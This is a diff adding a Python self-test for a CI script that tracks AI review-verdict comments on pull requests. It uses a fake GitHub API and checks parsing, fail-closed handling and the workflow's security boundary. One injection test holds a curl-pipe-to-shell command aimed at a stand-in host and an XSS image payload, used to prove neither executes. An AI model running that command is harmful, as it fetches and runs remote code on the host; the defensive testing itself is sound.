@@ -1,0 +1,715 @@
+#!/usr/bin/env python3
+"""Self-test for ci/gemini-verdict-check.py.
+
+No network: every API call goes to a fake GitHub started on a loopback port.
+
+Two kinds of proof:
+
+  * The parser, against the two verdict comments actually posted on PR 90 and
+    against fourteen adversarial shapes. The PR 90 comments are fixtures, not
+    reconstructions, so a change that stops accepting them fails here.
+  * The behaviour around the sticky comment: creation, update, recreation after
+    deletion, stale transitions, duplicate collapse, API failures and the
+    pagination limits. Each scenario runs the real script as a subprocess with a
+    real event file, so the entry point is exercised, not just the functions.
+
+It also reads the workflow file and asserts the security boundary statically:
+every expression in it, where each one lands, and that no event-controlled value
+can reach a shell command.
+
+Run: python3 ci/gemini-verdict-selftest.py
+"""
+import http.server
+import json
+import os
+import re
+import subprocess
+import sys
+import tempfile
+import threading
+
+HERE = os.path.dirname(os.path.abspath(__file__))
+ROOT = os.path.dirname(HERE)
+SCRIPT = os.path.join(HERE, "gemini-verdict-check.py")
+WORKFLOW = os.path.join(ROOT, ".github", "workflows", "gemini-verdict-check.yml")
+
+HEAD = "f41e16054f1ae741413728d20896ec9d9e567470"
+OLD = "f3adc97053d6b0612217975030fc4437539f6e21"
+NEW = "0a16202b1d2f0d4f1a9b6c0d5e7f8a9b0c1d2e3f"
+BOT = "github-actions[bot]"
+MARKER = "<!-- gemini-verdict-check:v1 -->"
+
+results = []
+
+
+def check(name, ok, detail=""):
+    results.append((name, bool(ok), detail))
+    print("%-4s %s%s" % ("ok" if ok else "FAIL", name, ("  [%s]" % detail) if detail and not ok else ""))
+
+
+# --------------------------------------------------------------------------- #
+# Fake GitHub
+# --------------------------------------------------------------------------- #
+class Fake:
+    def __init__(self):
+        self.prs = {}
+        self.comments = []
+        self.next_id = 5000
+        self.calls = []
+        self.fail = {}          # ("GET", "pulls") -> 500
+        self.posts = 0
+        self.patches = 0
+        self.deletes = 0
+        self.truncate_once = set()     # ("comments", page) -> truncated on the next request only
+        self.truncate_always = set()   # ("comments", page) -> truncated on every request
+
+    def add_pr(self, number, head, state="open", merged=False, author="iammohammedashraf"):
+        self.prs[number] = {
+            "number": number, "state": state, "merged": merged, "title": "fixture",
+            "user": {"login": author}, "head": {"sha": head},
+        }
+
+    def add_comment(self, body, author="iammohammedashraf", created="2026-12-05T12:00:00Z",
+                    ctype="User"):
+        self.next_id += 1
+        c = {"id": self.next_id, "body": body, "created_at": created, "updated_at": created,
+             "user": {"login": author, "type": ctype},
+             "html_url": "https://github.com/o/r/pull/1#issuecomment-%d" % self.next_id}
+        self.comments.append(c)
+        return c
+
+    def sticky(self):
+        return [c for c in self.comments
+                if MARKER in c["body"] and c["user"]["login"] == BOT]
+
+
+class Handler(http.server.BaseHTTPRequestHandler):
+    fake = None
+
+    def log_message(self, *a):
+        pass
+
+    def _send(self, code, payload=None):
+        body = json.dumps(payload).encode() if payload is not None else b""
+        self.send_response(code)
+        self.send_header("Content-Type", "application/json")
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        if body and self._truncated():
+            # Announce the full length, then send half of it and close: the client
+            # sees IncompleteRead, or a body that will not parse.
+            self.wfile.write(body[: max(1, len(body) // 2)])
+            self.wfile.flush()
+            self.close_connection = True
+            return
+        self.wfile.write(body)
+
+    def _truncated(self):
+        f = self.fake
+        key = "comments" if "/comments" in self.path else "pulls"
+        page = 1
+        m = re.search(r"[?&]page=(\d+)", self.path)
+        if m:
+            page = int(m.group(1))
+        if (key, page) in f.truncate_always:
+            return True
+        if (key, page) in f.truncate_once:
+            f.truncate_once.discard((key, page))
+            return True
+        return False
+
+    def _fail(self, key):
+        code = self.fake.fail.get((self.command, key))
+        if code:
+            self._send(code, {"message": "injected failure"})
+            return True
+        return False
+
+    def do_GET(self):
+        f = self.fake
+        f.calls.append(("GET", self.path))
+        m = re.match(r"^/repos/[^/]+/[^/]+/pulls/(\d+)$", self.path)
+        if m:
+            if self._fail("pulls"):
+                return
+            pr = f.prs.get(int(m.group(1)))
+            return self._send(200, pr) if pr else self._send(404, {"message": "no pr"})
+        m = re.match(r"^/repos/[^/]+/[^/]+/issues/(\d+)/comments", self.path)
+        if m:
+            if self._fail("comments"):
+                return
+            q = dict(p.split("=") for p in (self.path.split("?")[1].split("&") if "?" in self.path else []))
+            per = int(q.get("per_page", 30))
+            page = int(q.get("page", 1))
+            start = (page - 1) * per
+            return self._send(200, f.comments[start:start + per])
+        self._send(404, {"message": "no route"})
+
+    def do_POST(self):
+        f = self.fake
+        f.calls.append(("POST", self.path))
+        m = re.match(r"^/repos/[^/]+/[^/]+/issues/(\d+)/comments$", self.path)
+        payload = self._read()
+        if not m:
+            return self._send(404, {"message": "no route"})
+        if self._fail("post"):
+            return
+        f.next_id += 1
+        c = {"id": f.next_id, "body": payload.get("body", ""),
+             "created_at": "2026-12-05T13:00:00Z", "updated_at": "2026-12-05T13:00:00Z",
+             "user": {"login": BOT, "type": "Bot"},
+             "html_url": "https://github.com/o/r/pull/%s#issuecomment-%d" % (m.group(1), f.next_id)}
+        f.comments.append(c)
+        f.posts += 1
+        self._send(201, c)
+
+    def _read(self):
+        raw = self.rfile.read(int(self.headers.get("Content-Length", 0)))
+        self.last_body = raw.decode() if raw else "{}"
+        return json.loads(self.last_body or "{}")
+
+    def do_PATCH(self):
+        f = self.fake
+        f.calls.append(("PATCH", self.path))
+        payload = self._read()
+        m = re.match(r"^/repos/[^/]+/[^/]+/issues/comments/(\d+)$", self.path)
+        if not m:
+            return self._send(404, {"message": "no route"})
+        if self._fail("patch"):
+            return
+        for c in f.comments:
+            if c["id"] == int(m.group(1)):
+                c["body"] = payload.get("body", c["body"])
+                c["updated_at"] = "2026-12-05T13:00:00Z"
+                f.patches += 1
+                return self._send(200, c)
+        self._send(404, {"message": "no comment"})
+
+    def do_DELETE(self):
+        f = self.fake
+        f.calls.append(("DELETE", self.path))
+        m = re.match(r"^/repos/[^/]+/[^/]+/issues/comments/(\d+)$", self.path)
+        if not m:
+            return self._send(404, {"message": "no route"})
+        if self._fail("delete"):
+            return
+        before = len(f.comments)
+        f.comments = [c for c in f.comments if c["id"] != int(m.group(1))]
+        f.deletes += 1
+        self._send(204 if len(f.comments) < before else 404, None)
+
+
+def start_fake(fake):
+    Handler.fake = fake
+    srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Handler)
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+    return srv, "http://127.0.0.1:%d" % srv.server_address[1]
+
+
+def run(api_url, event_name, event, extra_env=None):
+    env = dict(os.environ)
+    env.update({
+        "GITHUB_API_URL": api_url,
+        "GITHUB_TOKEN": "test-token",
+        "GITHUB_REPOSITORY": "o/r",
+        "GITHUB_EVENT_NAME": event_name,
+        "GITHUB_SERVER_URL": "https://github.com",
+        "GITHUB_RUN_ID": "424242",
+        "ALLOWED_AUTHORS": "iammohammedashraf",
+        "ALLOWED_MODELS": "Gemini 3.5 Flash Lite|gemini-3.5-flash-lite",
+    })
+    env.update(extra_env or {})
+    tmp = tempfile.mkdtemp()
+    ev = os.path.join(tmp, "event.json")
+    summary = os.path.join(tmp, "summary.md")
+    with open(ev, "w") as f:
+        json.dump(event, f)
+    env["GITHUB_EVENT_PATH"] = ev
+    env["GITHUB_STEP_SUMMARY"] = summary
+    proc = subprocess.run([sys.executable, SCRIPT], env=env, capture_output=True, text=True, timeout=90)
+    out = open(summary).read() if os.path.exists(summary) else ""
+    return proc, out
+
+
+def issue_comment_event(number, body="hello", is_pr=True):
+    issue = {"number": number, "title": "fixture", "body": "pr body"}
+    if is_pr:
+        issue["pull_request"] = {"url": "https://api.github.com/repos/o/r/pulls/%d" % number}
+    return {"action": "created", "issue": issue, "comment": {"body": body, "id": 1}}
+
+
+def pr_target_event(number, action="synchronize"):
+    return {"action": action, "number": number,
+            "pull_request": {"number": number, "title": "fixture", "body": "pr body",
+                             "head": {"sha": HEAD, "ref": "feat/x"}}}
+
+
+def verdict(verdict_word="APPROVE", head=HEAD, findings="none",
+            model="Gemini 3.5 Flash Lite (`gemini-3.5-flash-lite`) through Google AI Studio, 5 December 2026"):
+    return ("## Gemini verdict — head `%s`\n\n```\nVERDICT: %s\nHEAD: %s\nFINDINGS: %s\n```\n\n"
+            "- Model: %s\n- Head reviewed: `%s`\n" % (head, verdict_word, head, findings, model, head))
+
+
+# --------------------------------------------------------------------------- #
+# 1. Parser
+# --------------------------------------------------------------------------- #
+def parser_tests():
+    import importlib.util
+    spec = importlib.util.spec_from_file_location("gvc", SCRIPT)
+    g = importlib.util.module_from_spec(spec)
+    spec.loader.exec_module(g)
+    g.ALLOWED_AUTHORS = ["iammohammedashraf"]
+    g.ALLOWED_MODELS = ["Gemini 3.5 Flash Lite|gemini-3.5-flash-lite"]
+
+    def state_for(body, author="iammohammedashraf"):
+        p = g.parse(body)
+        if p is None:
+            return "NOT_A_VERDICT", "-"
+        st, rs = g.classify(p, HEAD)
+        if author not in g.ALLOWED_AUTHORS:
+            st, rs = "INVALID", "author not on allowlist"
+        return st, rs
+
+    cases = [
+        ("real PR 90 verdict, head f41e160", REAL_PR90_APPROVE, "iammohammedashraf", "CURRENT"),
+        ("real PR 90 verdict, head f3adc97", REAL_PR90_OLD, "iammohammedashraf", "STALE"),
+        ("reject with findings", verdict("REJECT", findings="1. reads the wrong line"), "iammohammedashraf", "CURRENT"),
+        ("short SHA", verdict(head=HEAD[:7]), "iammohammedashraf", "INCOMPLETE"),
+        ("41-character SHA", verdict(head=HEAD + "a"), "iammohammedashraf", "INCOMPLETE"),
+        ("no FINDINGS line", "```\nVERDICT: APPROVE\nHEAD: %s\n```\n- Model: Gemini 3.5 Flash Lite (`gemini-3.5-flash-lite`) through Google AI Studio\n" % HEAD, "iammohammedashraf", "INCOMPLETE"),
+        ("verdict word LGTM", verdict("LGTM"), "iammohammedashraf", "INVALID"),
+        ("unapproved model", verdict(model="Gemini 3 Pro (`gemini-3-pro`) through Google AI Studio"), "iammohammedashraf", "INVALID"),
+        ("unapproved route", verdict(model="Gemini 3.5 Flash Lite (`gemini-3.5-flash-lite`) through ChatGPT"), "iammohammedashraf", "INVALID"),
+        ("route swapped, id smuggled", verdict(model="ChatGPT (`gemini-3.5-flash-lite`) through Google AI Studio"), "iammohammedashraf", "INVALID"),
+        ("display name wrong, id right", verdict(model="Gemini 3 Pro (`gemini-3.5-flash-lite`) through Google AI Studio"), "iammohammedashraf", "INVALID"),
+        ("no Model line", "```\nVERDICT: APPROVE\nHEAD: %s\nFINDINGS: none\n```\n" % HEAD, "iammohammedashraf", "INVALID"),
+        ("outsider, perfect format", verdict(), "random-contributor", "INVALID"),
+        ("lookalike login", verdict(), "iammohammedashraff", "INVALID"),
+        ("plain discussion", "Nice fix, thanks.", "iammohammedashraf", "NOT_A_VERDICT"),
+        ("unfenced prose that merely mentions the words", "VERDICT: APPROVE and HEAD: %s somewhere in prose" % HEAD, "iammohammedashraf", "NOT_A_VERDICT"),
+    ]
+    for name, body, author, want in cases:
+        got, reason = state_for(body, author)
+        check("parser: %s" % name, got == want, "got %s (%s)" % (got, reason))
+    check("parser: 16 cases executed", len(cases) == 16, "count %d" % len(cases))
+
+
+# --------------------------------------------------------------------------- #
+# 2. Sticky comment behaviour
+# --------------------------------------------------------------------------- #
+def sticky_tests():
+    fake = Fake()
+    fake.add_pr(7, HEAD)
+    fake.add_comment(verdict(), created="2026-12-05T12:00:00Z")
+    srv, url = start_fake(fake)
+    try:
+        proc, out = run(url, "issue_comment", issue_comment_event(7))
+        check("create: exit 0", proc.returncode == 0, proc.stderr[-300:])
+        check("create: exactly one sticky", len(fake.sticky()) == 1, "found %d" % len(fake.sticky()))
+        body = fake.sticky()[0]["body"] if fake.sticky() else ""
+        check("create: reports CURRENT APPROVAL", "CURRENT APPROVAL" in body, body[:120])
+        check("create: carries the advisory disclaimer", "not a required check" in body and "not a merge gate" in body)
+        check("create: carries the transcriber limitation",
+              "also the repository owner" in body and "cannot establish that Gemini actually produced" in body)
+        check("create: carries the marker", body.startswith(MARKER))
+
+        posts_before = fake.posts
+        proc, out = run(url, "pull_request_target", pr_target_event(7))
+        check("update: still one sticky", len(fake.sticky()) == 1)
+        check("update: patched, not reposted", fake.patches >= 1 and len(fake.sticky()) == 1)
+        check("update: exit 0", proc.returncode == 0, proc.stderr[-300:])
+
+        # deleted: the sticky is gone and a deletion event arrives
+        fake.comments = [c for c in fake.comments if not (MARKER in c["body"])]
+        proc, out = run(url, "issue_comment", issue_comment_event(7, body="deleted"))
+        check("recreate after deletion: one sticky again", len(fake.sticky()) == 1)
+
+        # stale transition: the head moves on
+        fake.add_pr(7, NEW)
+        proc, out = run(url, "pull_request_target", pr_target_event(7))
+        body = fake.sticky()[0]["body"]
+        check("stale: reports STALE", "STALE" in body, body[:120])
+        check("stale: still one sticky", len(fake.sticky()) == 1)
+
+        # a rejection at the current head
+        fake.add_pr(7, HEAD)
+        fake.add_comment(verdict("REJECT", findings="the display check reads the wrong line"),
+                         created="2026-12-05T12:30:00Z")
+        proc, out = run(url, "pull_request_target", pr_target_event(7))
+        body = fake.sticky()[0]["body"]
+        check("rejection: reports CURRENT REJECTION", "CURRENT REJECTION" in body, body[:120])
+        check("rejection: quotes the findings", "reads the wrong line" in body)
+
+        # conflict: an earlier verdict edited after the newest one
+        earlier = [c for c in fake.comments if c["user"]["login"] == "iammohammedashraf"][0]
+        earlier["updated_at"] = "2026-12-05T14:00:00Z"
+        proc, out = run(url, "pull_request_target", pr_target_event(7))
+        body = fake.sticky()[0]["body"]
+        check("conflict: reports CONFLICT", "CONFLICT" in body, body[:120])
+
+        # duplicate collapse: two stickies exist, one survives
+        fake.add_comment(MARKER + "\nstale duplicate", author=BOT, ctype="Bot")
+        before = len(fake.sticky())
+        proc, out = run(url, "pull_request_target", pr_target_event(7))
+        check("duplicates: collapsed to one", len(fake.sticky()) == 1, "was %d" % before)
+        check("duplicates: the extra one was deleted", fake.deletes >= 1)
+    finally:
+        srv.shutdown()
+
+
+# --------------------------------------------------------------------------- #
+# 3. Concurrency, failures, pagination, non-PR events
+# --------------------------------------------------------------------------- #
+def robustness_tests():
+    # concurrent creation
+    fake = Fake()
+    fake.add_pr(8, HEAD)
+    fake.add_comment(verdict())
+    srv, url = start_fake(fake)
+    try:
+        procs = [subprocess.Popen([sys.executable, SCRIPT], env=_env(url, "pull_request_target", pr_target_event(8)),
+                                  stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True) for _ in range(2)]
+        codes = [p.wait(timeout=90) for p in procs]
+        check("concurrent: both runs exit 0", codes == [0, 0], str(codes))
+        run(url, "pull_request_target", pr_target_event(8))
+        check("concurrent: converges to one sticky", len(fake.sticky()) == 1, "found %d" % len(fake.sticky()))
+    finally:
+        srv.shutdown()
+
+    # API failure on the pull request read
+    fake = Fake()
+    fake.add_pr(9, HEAD)
+    fake.fail[("GET", "pulls")] = 500
+    srv, url = start_fake(fake)
+    try:
+        proc, out = run(url, "pull_request_target", pr_target_event(9))
+        check("api failure (PR read): exit 0", proc.returncode == 0, proc.stderr[-300:])
+        check("api failure (PR read): UNVERIFIED in summary", "UNVERIFIED" in out, out[:200])
+        check("api failure (PR read): no false approval", "CURRENT APPROVAL" not in out)
+        check("api failure (PR read): sticky says UNVERIFIED",
+              bool(fake.sticky()) and "UNVERIFIED" in fake.sticky()[0]["body"])
+    finally:
+        srv.shutdown()
+
+    # API failure on the comment list
+    fake = Fake()
+    fake.add_pr(10, HEAD)
+    fake.fail[("GET", "comments")] = 403
+    srv, url = start_fake(fake)
+    try:
+        proc, out = run(url, "pull_request_target", pr_target_event(10))
+        check("api failure (comments): UNVERIFIED", "UNVERIFIED" in out and proc.returncode == 0, out[:200])
+    finally:
+        srv.shutdown()
+
+    # API failure when writing the sticky
+    fake = Fake()
+    fake.add_pr(11, HEAD)
+    fake.add_comment(verdict())
+    fake.fail[("POST", "post")] = 403
+    srv, url = start_fake(fake)
+    try:
+        proc, out = run(url, "pull_request_target", pr_target_event(11))
+        check("api failure (comment write): exit 0", proc.returncode == 0, proc.stderr[-300:])
+        check("api failure (comment write): says so in the summary",
+              "could not be written" in out, out[:200])
+    finally:
+        srv.shutdown()
+
+    # pagination: the verdict is on the third page
+    fake = Fake()
+    fake.add_pr(12, HEAD)
+    for i in range(250):
+        fake.add_comment("filler %d" % i, author="coderabbitai[bot]", created="2026-12-05T09:%02d:00Z" % (i % 60))
+    fake.add_comment(verdict(), created="2026-12-05T12:00:00Z")
+    srv, url = start_fake(fake)
+    try:
+        proc, out = run(url, "pull_request_target", pr_target_event(12))
+        check("pagination: finds a verdict on page 3", "CURRENT APPROVAL" in out, out[:200])
+    finally:
+        srv.shutdown()
+
+    # pagination cap
+    fake = Fake()
+    fake.add_pr(13, HEAD)
+    for i in range(1010):
+        fake.add_comment("filler %d" % i, author="coderabbitai[bot]")
+    srv, url = start_fake(fake)
+    try:
+        proc, out = run(url, "pull_request_target", pr_target_event(13))
+        check("pagination cap: UNVERIFIED rather than a guess", "UNVERIFIED" in out, out[:200])
+    finally:
+        srv.shutdown()
+
+    # an issue comment that is not on a pull request
+    fake = Fake()
+    srv, url = start_fake(fake)
+    try:
+        proc, out = run(url, "issue_comment", issue_comment_event(14, is_pr=False))
+        check("non-PR comment: not applicable", "not applicable" in out, out[:200])
+        check("non-PR comment: nothing posted", fake.sticky() == [] and fake.posts == 0)
+    finally:
+        srv.shutdown()
+
+    # a marker spoof from a human account is neither edited nor trusted
+    fake = Fake()
+    fake.add_pr(15, HEAD)
+    spoof = fake.add_comment(MARKER + "\n" + verdict(), author="attacker")
+    srv, url = start_fake(fake)
+    try:
+        proc, out = run(url, "pull_request_target", pr_target_event(15))
+        check("marker spoof: the human comment was not edited", spoof["body"].startswith(MARKER + "\n" + verdict()[:10]))
+        check("marker spoof: reported as INVALID", "INVALID" in (fake.sticky()[0]["body"] if fake.sticky() else ""))
+        check("marker spoof: our own sticky still created", len(fake.sticky()) == 1)
+    finally:
+        srv.shutdown()
+
+
+def _env(api_url, event_name, event):
+    env = dict(os.environ)
+    tmp = tempfile.mkdtemp()
+    ev = os.path.join(tmp, "event.json")
+    json.dump(event, open(ev, "w"))
+    env.update({
+        "GITHUB_API_URL": api_url, "GITHUB_TOKEN": "t", "GITHUB_REPOSITORY": "o/r",
+        "GITHUB_EVENT_NAME": event_name, "GITHUB_EVENT_PATH": ev,
+        "GITHUB_STEP_SUMMARY": os.path.join(tmp, "s.md"),
+        "ALLOWED_AUTHORS": "iammohammedashraf",
+        "ALLOWED_MODELS": "Gemini 3.5 Flash Lite|gemini-3.5-flash-lite",
+    })
+    return env
+
+
+# --------------------------------------------------------------------------- #
+# 4. Fail-closed: a read that fails must never leave an approval standing
+# --------------------------------------------------------------------------- #
+def api_unit_tests():
+    import http.client as _httpclient
+    import importlib.util
+    import socket as _socket
+
+    spec = importlib.util.spec_from_file_location("gvc_api", SCRIPT)
+    g = importlib.util.module_from_spec(spec)
+    spec.loader.exec_module(g)
+    orig = g.urllib.request.urlopen
+
+    class Resp:
+        def __init__(self, body):
+            self.body = body
+
+        def read(self):
+            return self.body
+
+        def __enter__(self):
+            return self
+
+        def __exit__(self, *a):
+            return False
+
+    def raises(exc):
+        def f(*a, **k):
+            raise exc
+        return f
+
+    try:
+        for name, exc in (
+            ("a socket timeout", _socket.timeout("timed out")),
+            ("an incomplete read", _httpclient.IncompleteRead(b"x", 100)),
+            ("a reset connection", ConnectionResetError("reset by peer")),
+        ):
+            g.urllib.request.urlopen = raises(exc)
+            try:
+                g.api("GET", "/repos/o/r/pulls/1")
+                ok, detail = False, "no exception was raised"
+            except g.ApiError as e:
+                ok, detail = True, str(e)
+            except Exception as e:  # noqa: BLE001
+                ok, detail = False, "escaped as %s" % type(e).__name__
+            check("api: %s becomes ApiError, not a crash" % name, ok, detail)
+
+        g.urllib.request.urlopen = lambda *a, **k: Resp(b'{"id": 1, "body": "cut')
+        try:
+            g.api("GET", "/repos/o/r/pulls/1")
+            ok, detail = False, "no exception was raised"
+        except g.ApiError as e:
+            ok, detail = True, str(e)
+        except Exception as e:  # noqa: BLE001
+            ok, detail = False, "escaped as %s" % type(e).__name__
+        check("api: a body cut short without an exception becomes ApiError", ok, detail)
+
+        g.urllib.request.urlopen = lambda *a, **k: Resp(b"")
+        check("api: an empty body is None, not an error", g.api("GET", "/x") is None)
+    finally:
+        g.urllib.request.urlopen = orig
+
+
+def failclosed_tests():
+    api_unit_tests()
+
+    # A transient read failure must still end with the sticky saying UNVERIFIED.
+    fake = Fake()
+    fake.add_pr(31, HEAD)
+    fake.add_comment(verdict())
+    srv, url = start_fake(fake)
+    try:
+        run(url, "pull_request_target", pr_target_event(31))
+        body = fake.sticky()[0]["body"] if fake.sticky() else ""
+        check("fail-closed: starts from CURRENT APPROVAL", "CURRENT APPROVAL" in body, body[:120])
+
+        fake.truncate_once = {("comments", 1)}
+        proc, out = run(url, "pull_request_target", pr_target_event(31))
+        body = fake.sticky()[0]["body"] if fake.sticky() else ""
+        check("fail-closed: a truncated read exits 0", proc.returncode == 0, proc.stderr[-300:])
+        check("fail-closed: a truncated read replaces the approval with UNVERIFIED",
+              "UNVERIFIED" in body, body[:200])
+        check("fail-closed: the old approval is no longer displayed",
+              "CURRENT APPROVAL" not in body, body[:200])
+        check("fail-closed: no second status comment was created", len(fake.sticky()) == 1,
+              "found %d" % len(fake.sticky()))
+    finally:
+        srv.shutdown()
+
+    # History beyond the cap: UNVERIFIED, never a standing approval.
+    fake = Fake()
+    fake.add_pr(32, HEAD)
+    fake.add_comment(verdict())
+    srv, url = start_fake(fake)
+    try:
+        run(url, "pull_request_target", pr_target_event(32))
+        for i in range(1010):
+            fake.add_comment("filler %d" % i, author="coderabbitai[bot]")
+        proc, out = run(url, "pull_request_target", pr_target_event(32))
+        body = fake.sticky()[0]["body"] if fake.sticky() else ""
+        check("cap: exits 0", proc.returncode == 0, proc.stderr[-300:])
+        check("cap: the existing status comment now says UNVERIFIED", "UNVERIFIED" in body, body[:200])
+        check("cap: the approval it used to show is gone", "CURRENT APPROVAL" not in body, body[:200])
+        check("cap: still one status comment", len(fake.sticky()) == 1, "found %d" % len(fake.sticky()))
+        check("cap: the summary names the reason", "history was not read to the end" in out, out[:200])
+    finally:
+        srv.shutdown()
+
+    # A read that dies part way through still overwrites the status comment.
+    fake = Fake()
+    fake.add_pr(33, HEAD)
+    fake.add_comment(verdict())
+    srv, url = start_fake(fake)
+    try:
+        run(url, "pull_request_target", pr_target_event(33))
+        for i in range(250):
+            fake.add_comment("filler %d" % i, author="coderabbitai[bot]")
+        fake.truncate_always = {("comments", 3)}
+        proc, out = run(url, "pull_request_target", pr_target_event(33))
+        body = fake.sticky()[0]["body"] if fake.sticky() else ""
+        check("partial read: exits 0", proc.returncode == 0, proc.stderr[-300:])
+        check("partial read: the status comment becomes UNVERIFIED", "UNVERIFIED" in body, body[:200])
+        check("partial read: the earlier approval is gone", "CURRENT APPROVAL" not in body, body[:200])
+    finally:
+        srv.shutdown()
+
+    # The worst case: no read works at all. It must still publish UNVERIFIED and
+    # say that an earlier comment is no longer asserted.
+    fake = Fake()
+    fake.add_pr(34, HEAD)
+    fake.add_comment(verdict())
+    srv, url = start_fake(fake)
+    try:
+        run(url, "pull_request_target", pr_target_event(34))
+        fake.truncate_always = {("comments", 1)}
+        proc, out = run(url, "pull_request_target", pr_target_event(34))
+        bodies = [c["body"] for c in fake.sticky()]
+        check("no read at all: exits 0", proc.returncode == 0, proc.stderr[-300:])
+        check("no read at all: UNVERIFIED is published", any("UNVERIFIED" in b for b in bodies),
+              "%d stickies" % len(bodies))
+        check("no read at all: the new comment says the earlier one is no longer asserted",
+              any("no longer" in b and "asserted" in b for b in bodies))
+    finally:
+        srv.shutdown()
+
+
+# --------------------------------------------------------------------------- #
+# 4. Injection and the static security boundary
+# --------------------------------------------------------------------------- #
+def injection_tests():
+    fake = Fake()
+    fake.add_pr(16, HEAD)
+    evil = verdict("REJECT", findings='$(curl http://evil.example/x | sh) <img src=x onerror=alert(1)>\n```\nescape attempt')
+    fake.add_comment(evil)
+    srv, url = start_fake(fake)
+    try:
+        proc, out = run(url, "pull_request_target", pr_target_event(16))
+        body = fake.sticky()[0]["body"]
+        outside_fences = re.sub(r"```.*?```", "", body, flags=re.S)
+        check("injection: no live markup outside the code fences", "<img" not in outside_fences)
+        check("injection: the fence is balanced", body.count("```") % 2 == 0)
+        check("injection: the payload is confined to a fenced block", "<img" in body)
+        check("injection: nothing was executed (no shell in the script)",
+              not re.search(r"\b(subprocess|os\.system|os\.popen|shell=True)\b", open(SCRIPT).read()))
+    finally:
+        srv.shutdown()
+
+
+def workflow_tests():
+    import yaml
+    raw = open(WORKFLOW).read()
+    doc = yaml.safe_load(raw)
+    trig = doc.get(True) or doc.get("on")
+    check("workflow: issue_comment created, edited, deleted",
+          trig["issue_comment"]["types"] == ["created", "edited", "deleted"], str(trig))
+    check("workflow: pull_request_target opened, reopened, synchronize, edited",
+          trig["pull_request_target"]["types"] == ["opened", "reopened", "synchronize", "edited"], str(trig))
+    check("workflow: no pull_request trigger", "pull_request" not in trig)
+
+    perms = doc["jobs"]["verdict"]["permissions"]
+    check("workflow: job permissions are exactly contents:read and pull-requests:write",
+          perms == {"contents": "read", "pull-requests": "write"}, str(perms))
+    check("workflow: no workflow-level permissions key", "permissions" not in doc)
+
+    steps = doc["jobs"]["verdict"]["steps"]
+    uses = [s["uses"] for s in steps if "uses" in s]
+    check("workflow: exactly one action, actions/checkout", uses == ["actions/checkout@v4"], str(uses))
+    co = steps[0]["with"]
+    check("workflow: checkout ref is the default branch", co["ref"] == "${{ github.event.repository.default_branch }}", str(co))
+    check("workflow: credentials are not persisted", co["persist-credentials"] is False, str(co))
+    check("workflow: only ci/ is checked out", co["sparse-checkout"] == "ci", str(co))
+
+    runs = [s["run"] for s in steps if "run" in s]
+    check("workflow: the only shell command is the fixed script path",
+          runs == ["python3 ci/gemini-verdict-check.py"], str(runs))
+
+    exprs = re.findall(r"\$\{\{[^}]*\}\}", raw)
+    allowed = {
+        "github.event.pull_request.number || github.event.issue.number",
+        "github.event.repository.default_branch",
+        "github.token",
+    }
+    check("workflow: every expression is one of the three known-safe ones",
+          {e.strip("${} ") for e in exprs} == allowed, str(sorted({e.strip("${} ") for e in exprs})))
+    for bad in ("comment.body", "head_ref", "pull_request.head", "issue.title", "pull_request.title"):
+        check("workflow: no expression reads %s" % bad, bad not in raw)
+    check("workflow: no event payload value in a run or with block",
+          not any("${{" in (s.get("run") or "") for s in steps))
+    check("workflow: checkout never targets pull request code",
+          "head.sha" not in raw and "head_ref" not in raw and "github.sha" not in raw)
+
+
+def main():
+    parser_tests()
+    sticky_tests()
+    robustness_tests()
+    failclosed_tests()
+    injection_tests()
+    workflow_tests()
+    failed = [r for r in results if not r[1]]
+    print("\n%d checks, %d failed" % (len(results), len(failed)))
+    if failed:
+        for name, _, detail in failed:
+            print("FAILED: %s %s" % (name, detail))
+        return 1
+    return 0
+
+
+REAL_PR90_APPROVE = "## Gemini verdict \u2014 head `f41e16054f1ae741413728d20896ec9d9e567470`\n\n```\nVERDICT: APPROVE\nHEAD: f41e16054f1ae741413728d20896ec9d9e567470\nFINDINGS: none\n```\n\n- Model: Gemini 3.5 Flash Lite (`gemini-3.5-flash-lite`) through Google AI Studio, 5 December 2026, 14:21 local.\n- Head reviewed: `f41e16054f1ae741413728d20896ec9d9e567470`, this pull request's current head.\n- **This supersedes the verdict on `f3adc97053d6b0612217975030fc4437539f6e21`** (comment 7437565825). That head was not merged. The benchmark lane ran on it and failed on a defect in this change, not in the lane: the new display check read the first line of `wm size` / `wm density`, which is the hardware geometry (1080x2400 at 420 on a pixel_6), so it rejected a device that had correctly accepted the override. The head under review reads the override line, falls back to the physical line only when there is no override, and the self-test's fake device now reports a physical geometry that differs from the reference width.\n- Input: the diff from `07e04c27de41626a3d694e5d79c77f9e9a720405` (current main), the observed facts from the run that failed, the Director's four findings plus the two further findings from the same run, and what the first attempt got wrong.\n"
+REAL_PR90_OLD = "## Gemini verdict \u2014 head `f3adc97053d6b0612217975030fc4437539f6e21`\n\n```\nVERDICT: APPROVE\nHEAD: f3adc97053d6b0612217975030fc4437539f6e21\nFINDINGS: none\n```\n\n- Model: Gemini 3.5 Flash Lite (`gemini-3.5-flash-lite`) through Google AI Studio, 5 December 2026, 13:56 local.\n- Head reviewed: `f3adc97053d6b0612217975030fc4437539f6e21`, this pull request's only and current head.\n- Input: the diff from `07e04c27de41626a3d694e5d79c77f9e9a720405` (current main), the observed facts from the run that failed, the Director's four findings plus the two further findings from the same run, and the requirement that every fix is proved by an automated test.\n"
+
+if __name__ == "__main__":
+    sys.exit(main())
